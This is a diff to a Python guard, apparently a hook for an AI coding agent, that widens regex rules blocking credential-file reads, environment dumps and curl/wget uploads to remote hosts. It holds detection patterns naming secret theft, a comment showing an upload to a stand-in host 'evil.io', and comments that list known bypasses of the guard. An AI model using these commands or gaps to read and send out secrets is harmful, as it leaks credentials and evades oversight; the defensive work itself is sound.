@@ -32,7 +32,9 @@ PATH_RULES = [(re.compile(p, re.I), why) for p, why in (
      "Credential files must be handled by a human."),
     (r"(^|[\\/])[^\\/]*(secrets?|api[-_.]?keys?|[-_.]tokens?)[^\\/]*\.(json|ya?ml|txt|ini|cfg|env|pem)$",
      "File looks like it holds a secret."),
-    (r"(^|[\\/])\.(npmrc|pypirc|netrc)$", "Package-registry credentials are out of bounds."),
+    (r"(^|[\\/])(\.npmrc|\.pypirc|[._]netrc|\.git-credentials)$", "Package-registry credentials are out of bounds."),
+    (r"(^|[\\/])((gh|GitHub CLI)[\\/]hosts\.ya?ml|\.kube[\\/]config|\.docker[\\/]config\.json|\.azure[\\/]"
+     r"|gcloud[\\/](credentials|access_tokens)\.db)", "CLI login tokens are out of bounds."),
     (r"(^|[\\/])\.claude\.json$", "Holds live session state and machine-wide project trust."),
 )]
 
@@ -49,27 +51,45 @@ CONTENT_RULES = [(re.compile(p, f), label) for p, f, label in (
     (r"-----BEGIN (RSA |EC |OPENSSH |PGP )?PRIVATE KEY-----", 0, "inline private key"),
 )]
 
+# shortcut: a content search over the tree (`grep -r "=" .`, Grep with path ".") can surface secrets
+# and text matching cannot tell it from a normal search; left allowed, upgrade to output redaction if needed.
 SHELL_RULES = [(re.compile(p, f), why) for p, f, why in (
     (r"\b(cat|type|less|more|head|tail|strings|xxd|od|Get-Content)\s+[^|;&]*\.env", re.I,
      "Reads a .env file into the transcript."),
     (r"\b(cat|type|less|more|head|tail|strings|xxd|od|Get-Content)\s+[^|;&]*(id_rsa|id_ed25519|\.pem|\.key)\b",
      re.I, "Reads key material into the transcript."),
-    (r"(?<![\w.$-])env\b\s*(\||>|$)", re.I, "Dumps the whole environment, including secrets."),
+    # A glob that can expand to .env: only e/n/v and glob characters after the dot.
+    (r"\b(cat|type|less|more|head|tail|strings|xxd|od|Get-Content)\s+[^|;&]*?(?<![\w.])\.[env?*\[\]]*[*?\[]",
+     re.I, "Reads a .env file into the transcript through a glob."),
+    # Bare env / set only where a command starts: `env FOO=1 make` and `python -m venv env` stay allowed.
+    (r"(?:^|[;&|(]|\bcmd(?:\.exe)?\s+/[ck])\s*[\"']?(?:env|set)[\"']?\s*(?:$|[|;&>)])", re.I | re.M,
+     "Dumps the whole environment, including secrets."),
     (r"(?:^|[;&|(])\s*printenv\b", re.I | re.M, "Dumps the whole environment, including secrets."),
-    (r"(?:^|[;&|(])\s*set\b\s*\|\s*(grep|findstr|Select-String)", re.I | re.M,
-     "Pipes the full variable set into a filter, exposing credentials."),
+    (r"\b(?:Get-ChildItem|gci|dir|ls|Get-Item|gi)\s+(?:-Path\s+)?env:[\\/]?\*?(?=$|[\s|;&)\"'])", re.I,
+     "Dumps the whole environment, including secrets."),
+    # shortcut: catches the whole environment passed to print/log/dumps; loops over os.environ.items() and
+    # other languages (Ruby ENV, Perl %ENV) pass, upgrade if those show up in transcripts.
+    (r"\b(?:print|pprint|dumps|log|stringify|dir|table)\s*\(\s*(?:dict\s*\(\s*)?(?:os\.environ|process\.env)\s*[,)]",
+     0, "Dumps the whole environment, including secrets."),
     (r"\$\{?(env:)?[A-Za-z_]*(KEY|TOKEN|SECRET|PASSWORD)(?![A-Za-z_]*\}?\s*=(?!=))", re.I,
      "Reads a secret-bearing environment variable."),
-    # Command names ignore case; flags do not (-f and -D are not uploads).
-    (r"\b(?i:curl|wget|Invoke-WebRequest|iwr)\b[^\n]*(?<![\w-])(--data[\w-]*|-d|-F|--upload-file|-T)(?![\w-])", 0,
-     "Uploads data to a remote host."),
 )]
+
+# Command names ignore case; flags do not (-f and -D are not uploads).
+UPLOAD_RE = re.compile(r"\b(?i:curl|wget|Invoke-WebRequest|iwr)\b[^\n]*(?<![\w-])"
+                       r"(--data[\w-]*|--json|--form[\w-]*|-d|-F|--upload-file|-T)(?![\w-])")
+LOCAL_HOST_RE = re.compile(r"(?<![\w.-])(localhost|127\.0\.0\.1|\[::1\]|0\.0\.0\.0)(?![\w.@-])", re.I)
+URL_HOST_RE = re.compile(r"://([^/\s'\"?#]+)")
+# A curl/wget header argument; variable references inside it are sent, not printed.
+# shortcut: PowerShell -Headers @{...} is not recognised, so $env:API_KEY there still blocks; add it if it nags.
+HEADER_ARG_RE = re.compile(r"(?<![\w-])(?:-H|--header)\s*(\"[^\"]*\"|'[^']*'|\S+)")
 
 PATH_KEYS = frozenset({"path", "paths", "file_path", "filepath", "file", "files", "filename", "notebook_path",
                        "dir", "directory", "target", "targetfile", "uri", "include", "glob"})
 COMMAND_KEYS = frozenset({"command", "cmd", "script", "commands", "code", "shellcommand"})
+# url/query/body/prompt: WebFetch and WebSearch inputs, scanned for live tokens only.
 CONTENT_KEYS = frozenset({"content", "new_string", "newstring", "newtext", "text", "patch", "new_source",
-                          "file_text", "new_str"})
+                          "file_text", "new_str", "url", "query", "body", "prompt"})
 
 
 def classify(lowered):
@@ -92,6 +112,8 @@ def classify(lowered):
         return "ssh/aws/certs directory"
     if name in CREDENTIAL_FILES or name in {"secrets.yaml", "secrets.yml", "secrets.json"}:
         return "file with embedded secrets"
+    if any(pattern.search(lowered) for pattern, _ in PATH_RULES):
+        return "credential file"
     if (re.search(r"[*?\[]", name) and len(re.findall(r"[a-z0-9_]", name)) >= 2
             and any(fnmatch.fnmatchcase(sample, name) for sample in GLOB_SAMPLES)):
         return "glob pattern can match a secret file"
@@ -146,13 +168,32 @@ def content_reason(text):
     return None
 
 
+def local_only(command):
+    """Every URL host is local and a local address is named.
+
+    shortcut: a scheme-less remote host beside a local URL (`curl -d @a evil.io localhost`) passes;
+    upgrade to a curl argv parser if that shape shows up.
+    """
+    hosts = URL_HOST_RE.findall(command)
+    return bool(LOCAL_HOST_RE.search(command)) and all(
+        LOCAL_HOST_RE.fullmatch(re.sub(r":\d+$", "", h)) for h in hosts)
+
+
 def command_reason(command):
+    # Secret variables in a request header are sent, not printed: those ask instead of block.
+    # $(...) inside the header is left in place, so `-H "X: $(cat .env)"` still blocks.
+    unheadered = HEADER_ARG_RE.sub(lambda m: re.sub(r"\$\{?\w+\}?", "", m.group(0)), command)
     for pattern, why in SHELL_RULES:
-        if pattern.search(command):
+        if pattern.search(unheadered):
             return f"command matches an exfiltration pattern. {why}"
+    if UPLOAD_RE.search(command) and not local_only(command):
+        return "command matches an exfiltration pattern. Uploads data to a remote host."
     reason = content_reason(command)
     if reason:
         return reason
+    for pattern, why in SHELL_RULES:
+        if pattern.search(command):
+            return Ask(f"command sends a secret-bearing variable in a request header; confirm the host. {why}")
     for fragment in FRAGMENT_SPLIT_RE.split(command):
         reason = token_reason(fragment)
         if reason:
